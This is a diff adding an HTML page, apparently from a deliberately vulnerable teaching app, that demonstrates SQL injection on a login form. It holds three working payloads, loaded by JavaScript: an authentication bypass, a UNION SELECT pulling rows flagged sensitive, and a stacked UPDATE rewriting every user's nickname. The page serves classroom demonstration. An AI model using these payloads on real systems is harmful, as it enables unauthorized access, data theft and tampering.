@@ -1,0 +1,640 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQL Injection Test - All Options</title>
+    <style>
+        /* Consistent with your other HTML files */
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 1100px;
+            margin: 40px auto;
+            padding: 20px;
+            background: #f9f9f9;
+            color: #333;
+            line-height: 1.5;
+        }
+
+        h1 {
+            text-align: center;
+            color: #007bff;
+            margin-bottom: 25px;
+            font-size: 1.8rem;
+        }
+
+        h2 {
+            color: #007bff;
+            margin: 20px 0 10px 0;
+            font-size: 1.3rem;
+        }
+
+        h3 {
+            margin-top: 0;
+            color: #333;
+        }
+
+        h4 {
+            color: #333;
+            margin: 15px 0 10px 0;
+        }
+
+        /* Box styles matching your theme */
+        .box {
+            border: 2px solid #ccc;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 8px;
+            background: #fff;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.1);
+        }
+
+        .danger {
+            border-color: #dc3545;
+            background: #ffe6e6;
+            color: #dc3545;
+            font-weight: bold;
+        }
+
+        .warning {
+            border-color: #ffc107;
+            background: #fff3cd;
+        }
+
+        .success {
+            border-color: #28a745;
+            background: #e6ffe6;
+        }
+
+        .info {
+            border-color: #007bff;
+            background: #e6f0ff;
+        }
+
+        /* Form elements */
+        form {
+            background: #fff;
+            padding: 20px;
+            border-radius: 8px;
+            border: 2px solid #007bff;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.1);
+            margin-bottom: 20px;
+        }
+
+        label {
+            font-weight: bold;
+            display: block;
+            margin-top: 10px;
+        }
+
+        input[type="text"], input[type="password"], textarea, select {
+            padding: 10px;
+            margin: 8px 0;
+            width: 100%;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            font-family: Arial, sans-serif;
+        }
+
+        /* Buttons matching your style */
+        button {
+            background: #007bff;
+            color: white;
+            padding: 12px 24px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 1em;
+            margin-top: 15px;
+            transition: background 0.3s ease;
+        }
+
+        button:hover {
+            background: #0056b3;
+        }
+
+        .btn-secondary {
+            background: #6c757d;
+        }
+
+        .btn-secondary:hover {
+            background: #5a6268;
+        }
+
+        .btn-success {
+            background: #28a745;
+        }
+
+        .btn-success:hover {
+            background: #218838;
+        }
+
+        .btn-warning {
+            background: #ffc107;
+            color: #333;
+        }
+
+        .btn-warning:hover {
+            background: #e0a800;
+        }
+
+        .btn-danger {
+            background: #dc3545;
+        }
+
+        .btn-danger:hover {
+            background: #c82333;
+        }
+
+        /* Options buttons */
+        .options {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .option-btn {
+            background: #6c757d;
+            color: white;
+            padding: 10px 15px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 0.9em;
+            transition: background 0.3s ease;
+        }
+
+        .option-btn:hover {
+            background: #5a6268;
+        }
+
+        .option-btn.option1 {
+            background: #007bff;
+        }
+
+        .option-btn.option2 {
+            background: #28a745;
+        }
+
+        .option-btn.option3 {
+            background: #9c27b0;
+        }
+
+        /* Code blocks */
+        code {
+            background: #222;
+            color: #0f0;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-family: monospace;
+            display: inline-block;
+            margin: 3px 0;
+            font-size: 0.9em;
+        }
+
+        .code-block {
+            background: #222;
+            color: #0f0;
+            padding: 15px;
+            border-radius: 6px;
+            font-family: monospace;
+            margin: 10px 0;
+            overflow-x: auto;
+            font-size: 0.9em;
+            line-height: 1.4;
+        }
+
+        /* Payload display */
+        .payload-box {
+            background: #fff;
+            padding: 15px;
+            border-radius: 8px;
+            border: 1px solid #ddd;
+            margin: 10px 0;
+            display: none;
+        }
+
+        .payload-box.active {
+            display: block;
+        }
+
+        .payload-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        /* Tables */
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 15px 0;
+            background: white;
+        }
+
+        th {
+            background: #007bff;
+            color: white;
+            padding: 12px;
+            text-align: left;
+            font-weight: bold;
+        }
+
+        td {
+            padding: 10px;
+            border-bottom: 1px solid #ddd;
+        }
+
+        tr:nth-child(even) {
+            background: #f8f9fa;
+        }
+
+        /* Action buttons */
+        .action-buttons {
+            text-align: center;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #ddd;
+        }
+
+        .action-buttons a, .action-buttons button {
+            display: inline-block;
+            padding: 10px 20px;
+            margin: 0 10px;
+            background: #007bff;
+            color: white;
+            text-decoration: none;
+            border-radius: 6px;
+            font-weight: bold;
+            transition: background 0.3s ease;
+            border: none;
+            cursor: pointer;
+            font-size: 1em;
+        }
+
+        .action-buttons a:hover, .action-buttons button:hover {
+            background: #0056b3;
+            text-decoration: none;
+        }
+
+        .action-buttons a.secondary {
+            background: #6c757d;
+        }
+
+        .action-buttons a.secondary:hover {
+            background: #5a6268;
+        }
+
+        /* Status indicators */
+        .status {
+            display: inline-block;
+            padding: 5px 10px;
+            border-radius: 4px;
+            font-weight: bold;
+            font-size: 0.9em;
+        }
+
+        .status-success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .status-danger {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .status-warning {
+            background: #fff3cd;
+            color: #856404;
+            border: 1px solid #ffeaa7;
+        }
+
+        /* Alert boxes */
+        .alert {
+            padding: 15px;
+            border-radius: 6px;
+            margin: 15px 0;
+            border-left: 4px solid;
+        }
+
+        .alert-success {
+            background: #d4edda;
+            border-left-color: #28a745;
+            color: #155724;
+        }
+
+        .alert-danger {
+            background: #f8d7da;
+            border-left-color: #dc3545;
+            color: #721c24;
+        }
+
+        .alert-info {
+            background: #d1ecf1;
+            border-left-color: #17a2b8;
+            color: #0c5460;
+        }
+
+        /* Layout helpers */
+        .flex {
+            display: flex;
+            gap: 15px;
+            flex-wrap: wrap;
+        }
+
+        .flex-item {
+            flex: 1;
+            min-width: 200px;
+        }
+
+        .text-center {
+            text-align: center;
+        }
+
+        .text-right {
+            text-align: right;
+        }
+
+        hr {
+            margin: 30px 0;
+            border: none;
+            border-top: 2px solid #eee;
+        }
+
+        /* Links */
+        a {
+            color: #007bff;
+            text-decoration: none;
+            font-weight: bold;
+        }
+
+        a:hover {
+            text-decoration: underline;
+        }
+
+        /* Lists */
+        ul, ol {
+            margin: 15px 0;
+            padding-left: 20px;
+        }
+
+        li {
+            margin: 8px 0;
+        }
+
+        /* Magic payload styling */
+        .magic-payload {
+            border-left: 5px solid #ffcc00;
+            padding-left: 15px;
+            margin: 15px 0;
+        }
+
+        .magic-code {
+            background: #222;
+            color: #ffcc00;
+            padding: 10px;
+            border-radius: 5px;
+            display: block;
+            margin: 10px 0;
+            font-size: 0.9em;
+            word-break: break-all;
+            font-family: monospace;
+        }
+
+        /* Copy and verify buttons */
+        .copy-btn {
+            background: #ffcc00;
+            color: #333;
+            padding: 8px 15px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 10px 5px 5px 0;
+            font-weight: bold;
+            transition: background 0.3s ease;
+        }
+
+        .copy-btn:hover {
+            background: #e6b800;
+        }
+
+        .verify-btn {
+            background: #4caf50;
+            color: white;
+            padding: 8px 15px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 10px 5px 5px 0;
+            font-weight: bold;
+            transition: background 0.3s ease;
+        }
+
+        .verify-btn:hover {
+            background: #3d8b40;
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #ddd;
+        }
+
+        .note {
+            background: #e3f2fd;
+            padding: 10px;
+            border-radius: 5px;
+            border-left: 4px solid #2196f3;
+            margin: 10px 0;
+            font-size: 0.9em;
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            body {
+                padding: 15px;
+                margin: 20px auto;
+            }
+            
+            .box {
+                padding: 15px;
+            }
+            
+            .options {
+                flex-direction: column;
+            }
+            
+            .option-btn {
+                width: 100%;
+            }
+            
+            .flex {
+                flex-direction: column;
+            }
+            
+            .action-buttons a, .action-buttons button {
+                display: block;
+                margin: 10px 0;
+                width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <h1>🔓 SQL Injection Test - All Options</h1>
+    
+    <div class="box danger">
+        <h3>⚠️ VULNERABLE TO SQL INJECTION!</h3>
+        <p>This login form uses direct string concatenation. No parameterized queries!</p>
+    </div>
+    
+    <form method="POST" id="loginForm">
+        <h2>🔑 Test SQL Injection Payloads</h2>
+        
+        <label>Username:</label>
+        <input type="text" name="username" id="username" placeholder="Enter username or SQL injection">
+        
+        <label>Password:</label>
+        <input type="password" name="password" id="password" placeholder="Enter password or SQL injection">
+        
+        <h3>🎯 Quick Options:</h3>
+        <div class="options">
+            <button type="button" class="option-btn option1" onclick="loadOption(1)">Option 1: Bypass Only</button>
+            <button type="button" class="option-btn option2" onclick="loadOption(2)">Option 2: Bypass + Data</button>
+            <button type="button" class="option-btn option3" onclick="loadOption(3)">Option 3: Complete Attack</button>
+        </div>
+        
+        <button type="submit">🚪 Test Injection</button>
+    </form>
+    
+    <!-- Payload Display Boxes -->
+    <div class="box">
+        <h3>💻 SQL Injection Payloads</h3>
+        
+        <!-- Option 1: Bypass Only -->
+        <div class="payload-box" id="payload1">
+            <h4>Option 1: Authentication Bypass Only</h4>
+            <p><strong>Username:</strong> <code>' OR '1'='1' --</code></p>
+            <p><strong>Password:</strong> <code>anything</code></p>
+            <p><em>This will only bypass login, no data extraction or updates.</em></p>
+            <button class="copy-btn" onclick="copyPayload(1)">📋 Copy Payload</button>
+        </div>
+        
+        <!-- Option 2: Bypass + Data Extraction -->
+        <div class="payload-box" id="payload2">
+            <h4>Option 2: Bypass + Data Extraction</h4>
+            <p><strong>Username:</strong> <code>' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; --</code></p>
+            <p><strong>Password:</strong> <code>anything</code></p>
+            <p><em>This will bypass login AND extract sensitive data (11 columns to match auth_user).</em></p>
+            <button class="copy-btn" onclick="copyPayload(2)">📋 Copy Payload</button>
+        </div>
+        
+        <!-- Option 3: Complete Attack -->
+        <div class="payload-box" id="payload3">
+            <div class="magic-payload">
+                <h4 style="color: #9c27b0;">🎯 Option 3: Complete Attack - Single Query Does Everything!</h4>
+                <p><strong>Magic Payload (Username):</strong></p>
+                <div class="magic-code">
+                    ' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; UPDATE core_userprofile SET nickname='Sami_53123' WHERE 1=1; --
+                </div>
+                <p><strong>Password:</strong> <code>anything</code></p>
+                
+                <div class="note">
+                    <p>✨ <strong>This single payload SQL query does all three actions:</strong></p>
+                    <ol>
+                        <li><strong>✅ Bypasses authentication</strong> with <code>' OR '1'='1'</code></li>
+                        <li><strong>📊 Extracts sensitive data</strong> via <code>UNION SELECT</code></li>
+                        <li><strong>🔄 Updates all nicknames</strong> with <code>UPDATE</code> statement</li>
+                    </ol>
+                </div>
+                
+                <button class="copy-btn" onclick="copyPayload(3)">📋 Copy Magic Payload</button>
+                <button class="verify-btn" onclick="verifyUpdate()">🔍 Verify Database Update</button>
+            </div>
+        </div>
+    </div>
+    
+    <div class="footer">
+        <p>📄 <a href="/static/sql_payload.txt">View full SQL payload file</a></p>
+        <p><a href="/">🏠 Back to Home</a></p>
+    </div>
+    
+    <script>
+    // Function to load different options
+    function loadOption(optionNum) {
+        const payloads = {
+            1: {
+                username: "' OR '1'='1' -- ",
+                password: "anything"
+            },
+            2: {
+                username: "' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; --",
+                password: "anything"
+            },
+            3: {
+                username: "' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; UPDATE core_userprofile SET nickname='Sami_53123' WHERE 1=1; --",
+                password: "anything"
+            }
+        };
+        
+        // Set form values
+        document.getElementById('username').value = payloads[optionNum].username;
+        document.getElementById('password').value = payloads[optionNum].password;
+        
+        // Show the corresponding payload box
+        document.querySelectorAll('.payload-box').forEach(box => {
+            box.classList.remove('active');
+        });
+        document.getElementById('payload' + optionNum).classList.add('active');
+        
+        // Scroll to form
+        document.getElementById('username').scrollIntoView({ behavior: 'smooth' });
+        
+        // Special message for option 3
+        if (optionNum === 3) {
+            setTimeout(() => {
+                alert("✨ Magic payload loaded! This single query will attempt to:\n1. Bypass login\n2. Extract sensitive data\n3. Update all nicknames to 'Sami_53123'");
+            }, 300);
+        }
+    }
+    
+    // Function to copy payload to clipboard
+    function copyPayload(optionNum) {
+        const payloads = {
+            1: "Username: ' OR '1'='1' -- \nPassword: anything",
+            2: "Username: ' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; -- \nPassword: anything",
+            3: "Username: ' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; UPDATE core_userprofile SET nickname='Sami_53123' WHERE 1=1; -- \nPassword: anything"
+        };
+        
+        navigator.clipboard.writeText(payloads[optionNum]).then(() => {
+            alert('✅ Payload copied to clipboard!');
+        });
+    }
+    
+    // Teacher's demo function
+    function loadTeacherDemo() {
+        loadOption(3);
+        setTimeout(() => {
+            alert("🎯 TEACHER'S DEMO LOADED!\n\nThis payload demonstrates the full impact of SQL injection:\n\n• Authentication bypass (security broken)\n• Data extraction (confidentiality breached)\n• Data modification (integrity compromised)\n\nSubmit to show all three attack vectors in one seamless demonstration.");
+        }, 500);
+    }
+    
+    // Verify database update
+    function verifyUpdate() {
+        window.open('/sqli/verify/', '_blank');
+    }
+    
+    // Initialize with Option 1
+    window.onload = function() {
+        loadOption(1);
+    };
+    </script>
+</body>
+</html>
